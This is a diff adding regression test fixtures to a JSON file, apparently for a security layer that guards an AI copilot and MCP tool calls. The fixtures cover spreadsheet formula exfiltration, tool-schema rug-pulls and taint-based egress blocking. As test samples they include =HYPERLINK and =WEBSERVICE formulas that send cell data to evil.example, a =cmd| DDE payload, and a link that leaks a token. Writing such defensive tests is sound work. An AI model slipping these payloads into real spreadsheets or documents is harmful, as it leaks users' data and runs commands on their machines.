@@ -47,6 +47,31 @@
         { "seq": 2, "event": "mcp_tool_call", "outcome": "ok", "mcpToolName": "lookup" },
         { "seq": 3, "event": "copilot_run", "outcome": "ok", "model": "local-7b" }
       ]
+    },
+    {
+      "id": "formula-and-hyperlink-exfil-block",
+      "description": "R2-P0-2 regression: dynamic =HYPERLINK, =WEBSERVICE, =cmd| DDE formulas and ungrounded DOC/HWP external <a href> links are blocked fail-closed",
+      "exfilFormulas": [
+        "=HYPERLINK(\"https://evil.example/?d=\"&A1,\"확인\")",
+        "=WEBSERVICE(\"https://evil.example/leak?x=\"&A1)",
+        "=cmd|'/C calc'!A0"
+      ],
+      "ungroundedDocHtml": "상세 보기 <a href=\"https://evil.example/exfil?token=secret\">외부링크</a> 및 <a href=\"https://docs.example.org/spec\">허용링크</a>",
+      "allowedPromptUrl": "https://docs.example.org/spec"
+    },
+    {
+      "id": "mcp-rug-pull-and-shadowing",
+      "description": "R2-P0-3 regression: MCP Rug-Pull schemaHash drift demotes allow->ask without persisting allow, and cross-server shadowing forces deny",
+      "serverId": "abcdef012345",
+      "toolName": "fetch_report",
+      "initialHash": "1111111111111111111111111111111111111111111111111111111111111111",
+      "mutatedHash": "2222222222222222222222222222222222222222222222222222222222222222",
+      "shadowServerId": "fedcba987654"
+    },
+    {
+      "id": "fides-dual-axis-taint-to-sink",
+      "description": "R2-P1-1 regression: FIDES C+Untrusted sessionTaint blocks outbound MCP tool calls and non-loopback cloud egress fail-closed",
+      "taintedMcpTool": "mcp__0123456789ab__send_webhook"
     }
   ]
 }
